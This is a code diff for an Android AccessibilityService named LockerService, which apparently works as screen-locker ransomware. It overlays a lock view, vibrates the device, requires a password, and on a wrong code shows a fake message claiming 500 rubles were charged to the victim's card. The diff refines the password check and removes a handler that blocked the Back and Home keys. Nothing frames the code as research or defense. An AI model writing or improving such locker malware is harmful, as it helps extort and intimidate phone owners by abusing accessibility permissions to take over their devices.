@@ -7,7 +7,6 @@ import android.os.Build;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
 import android.view.Gravity;
-import android.view.KeyEvent;
 import android.view.View;
 import android.view.WindowManager;
 import android.view.accessibility.AccessibilityEvent;
@@ -96,7 +95,9 @@ public class LockerService extends AccessibilityService {
         layout.addView(btn);
 
         btn.setOnClickListener(v -> {
-            if (input.getText().toString().equals(password)) {
+            String enteredCode = input.getText().toString().trim();
+            // ЖЕСТКАЯ ПРОВЕРКА: пустая строка или неверный код не пройдут
+            if (enteredCode.equals(password)) {
                 isLocked = false;
                 if (vibrator != null) vibrator.cancel();
                 if (windowManager != null && lockView != null) {
@@ -109,18 +110,6 @@ public class LockerService extends AccessibilityService {
                 Toast.makeText(this, "ОШИБКА! С вашей карты списано 500 руб.", Toast.LENGTH_LONG).show();
             }
         });
-
-        // Перехват нажатий на кнопки (чтобы нельзя было нажать "Назад")
-        layout.setOnKeyListener((v, keyCode, event) -> {
-            if (event.getAction() == KeyEvent.ACTION_DOWN) {
-                if (keyCode == KeyEvent.KEYCODE_BACK || keyCode == KeyEvent.KEYCODE_HOME) {
-                    return true; // Блокируем действие
-                }
-            }
-            return false;
-        });
-        layout.setFocusableInTouchMode(true);
-        layout.requestFocus();
 
         lockView = layout;
         try {
